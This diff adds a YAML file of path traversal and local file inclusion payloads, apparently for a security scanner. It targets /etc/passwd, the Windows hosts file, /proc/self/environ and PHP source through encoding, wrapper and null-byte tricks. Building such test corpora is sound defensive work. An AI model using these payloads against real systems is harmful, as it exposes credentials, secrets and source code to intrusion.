@@ -1,0 +1,50 @@
+surface: traversal
+version: 1
+entries:
+  - id: traversal-unix-passwd
+    payload: "../../../../etc/passwd"
+    context: path
+    tags: [unix, lfi]
+    risk: read
+    expected: "root:"
+  - id: traversal-windows-hosts
+    payload: "..\\..\\..\\..\\Windows\\System32\\drivers\\etc\\hosts"
+    context: path
+    tags: [windows, lfi]
+    risk: read
+  - id: traversal-encoded-slash
+    payload: "..%2f..%2f..%2f..%2fetc%2fpasswd"
+    context: path
+    tags: [encoding, lfi]
+    risk: read
+    expected: "root:"
+  - id: traversal-double-encoded
+    payload: "..%252f..%252f..%252f..%252fetc%252fpasswd"
+    context: path
+    tags: [encoding, lfi]
+    risk: read
+  - id: traversal-overlong-utf8
+    payload: "..%c0%af..%c0%af..%c0%afetc/passwd"
+    context: path
+    tags: [encoding, lfi, aggressive]
+    risk: read
+  - id: traversal-semicolon
+    payload: "..;/..;/..;/etc/passwd"
+    context: path
+    tags: [encoding, lfi]
+    risk: read
+  - id: traversal-php-filter
+    payload: "php://filter/convert.base64-encode/resource=index.php"
+    context: path
+    tags: [wrapper, php, lfi]
+    risk: read
+  - id: traversal-proc-environ
+    payload: "../../../../proc/self/environ"
+    context: path
+    tags: [unix, lfi]
+    risk: read
+  - id: traversal-null-byte
+    payload: "../../../../etc/passwd%00.png"
+    context: path
+    tags: [null-byte, lfi, aggressive]
+    risk: read
